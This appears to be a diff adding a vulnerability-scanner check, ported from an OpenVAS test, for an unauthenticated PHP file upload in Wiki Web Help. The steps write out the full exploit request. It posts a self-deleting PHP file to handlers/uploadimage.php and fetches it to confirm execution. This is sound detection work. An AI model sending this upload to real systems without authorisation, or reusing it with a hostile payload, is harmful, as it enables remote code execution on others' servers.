@@ -1,0 +1,137 @@
+# Wiki Web Help <= 0.2.7 handlers/uploadimage.php unauthenticated arbitrary file upload (no CVE)
+#
+# handlers/uploadimage.php stores the uploaded "imagefile" under images/ without checking its type
+# or name, so an anonymous visitor can upload a .php file and run it.
+#
+# This feed WRITES to the target, so it is tagged `destructive` and only runs when the scan request
+# sets allow_destructive: true.
+#
+# Detection, for each usual folder (web root, /wwh, /wikiwebhelp):
+#   1. POST <dir>/handlers/uploadimage.php a one-line PHP file noctis<tok>.php whose code prints
+#      NOCTIS<a*b>END (the source holds "a*b", never the product) and then unlink()s itself.
+#      The handler answers {'response':'ok'} when it stored the file.
+#   2. GET <dir>/images/noctis<tok>.php: the server-computed product proves the upload ran as PHP
+#      (QoD 97); the file is gone afterwards.
+#   3. Upload accepted but the file not executed (images/ served as static files): QoD 75.
+#
+# Better than the NASL (2010/gb_wikihelp_41309.nasl): the uploaded file prints a per-run computed
+# marker and deletes itself, instead of leaving a page behind.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_wikihelp_41309.nasl (OID 1.3.6.1.4.1.25623.1.0.100702,
+# GPL-2.0-only).
+uid: 5dd073cf-570b-43f4-a188-a7092f0de65b
+name: "Wiki Web Help uploadimage.php unauthenticated arbitrary file upload"
+description: |
+  Wiki Web Help 0.2.7 and earlier store any file posted to handlers/uploadimage.php in the
+  images/ directory without authentication or type check, which lets a remote attacker upload
+  and run PHP code.
+
+  This check is destructive, because it writes a file to the target: it is skipped unless the
+  scan request sets allow_destructive. It posts, under the web root, /wwh and /wikiwebhelp, a
+  one-line PHP file that prints a per-run arithmetic result and deletes itself, then requests it
+  from images/. The computed result in the reply confirms that the upload ran as PHP; when the
+  upload is accepted but the file does not run, a lower-confidence finding is reported.
+cves: []
+severity: medium
+confidence_base: 0.30
+category: rce
+tags: [wikiwebhelp, php, file-upload, rce, intrusive, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/41309"
+  - "OpenVAS/Greenbone NASL 2010/gb_wikihelp_41309.nasl (GPL-2.0-only)"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ tok: rand_hex(8), a: rand_int(100000, 999999), b: rand_int(100, 999) }'
+    store_as: m
+
+  - id: mint-prod
+    action: script
+    code: 'm.a * m.b'
+    store_as: prod
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/wwh", "/wikiwebhelp"]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: upload
+    action: http_request
+    method: POST
+    path: "{{dir}}/handlers/uploadimage.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "multipart/form-data; boundary=----noctisx"
+    body: "------noctisx\r\nContent-Disposition: form-data; name=\"imagefile\"; filename=\"noctis{{m.tok}}.php\"\r\nContent-Type: application/octet-stream\r\n\r\n<?php echo 'NOCTIS'.({{m.a}}*{{m.b}}).'END'; @unlink(__FILE__); ?>\r\n------noctisx--\r\n"
+    store_as: up
+
+  - id: upload-ok
+    action: script
+    code: |
+      let b = if type_of(up.body) == "string" { up.body } else { "" };
+      up.status == 200 && b.contains("'response':'ok'")
+    store_as: stored
+
+  - id: run-upload
+    action: http_request
+    method: GET
+    path: "{{dir}}/images/noctis{{m.tok}}.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "stored == true"
+    store_as: run
+
+  - id: run-verify
+    action: script
+    code: |
+      let b = if type_of(run.body) == "string" { run.body } else { "" };
+      run.status == 200 && b.contains("NOCTIS" + prod + "END")
+    condition: "stored == true"
+    store_as: rce_hit
+
+  - id: rce-match
+    action: match
+    source: run.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "stored == true && rce_hit == true"
+    on_match:
+      stop: true
+      finding:
+        title: "Wiki Web Help unauthenticated file upload and PHP execution"
+        description: "handlers/uploadimage.php stores an anonymous upload as-is in images/, and a PHP file posted there was executed by the server."
+        remediation: "Update Wiki Web Help to a release that restricts uploads to images and requires authentication, and delete files left in images/."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/handlers/uploadimage.php stored noctis{{m.tok}}.php and GET {{dir}}/images/noctis{{m.tok}}.php returned NOCTIS{{prod}}END ({{m.a}}*{{m.b}} computed by the server; the file deleted itself)"
+
+  - id: upload-match
+    action: match
+    source: up.body
+    pattern: "'response':'ok'"
+    condition: "stored == true && rce_hit != true"
+    on_match:
+      stop: true
+      finding:
+        title: "Wiki Web Help unauthenticated file upload"
+        description: "handlers/uploadimage.php accepted an anonymous upload of a .php file, but the uploaded file did not run when requested from images/."
+        remediation: "Update Wiki Web Help to a release that restricts uploads to images and requires authentication, and delete files left in images/."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/handlers/uploadimage.php answered ok for noctis{{m.tok}}.php; GET {{dir}}/images/noctis{{m.tok}}.php returned status {{run.status}} without the computed marker"
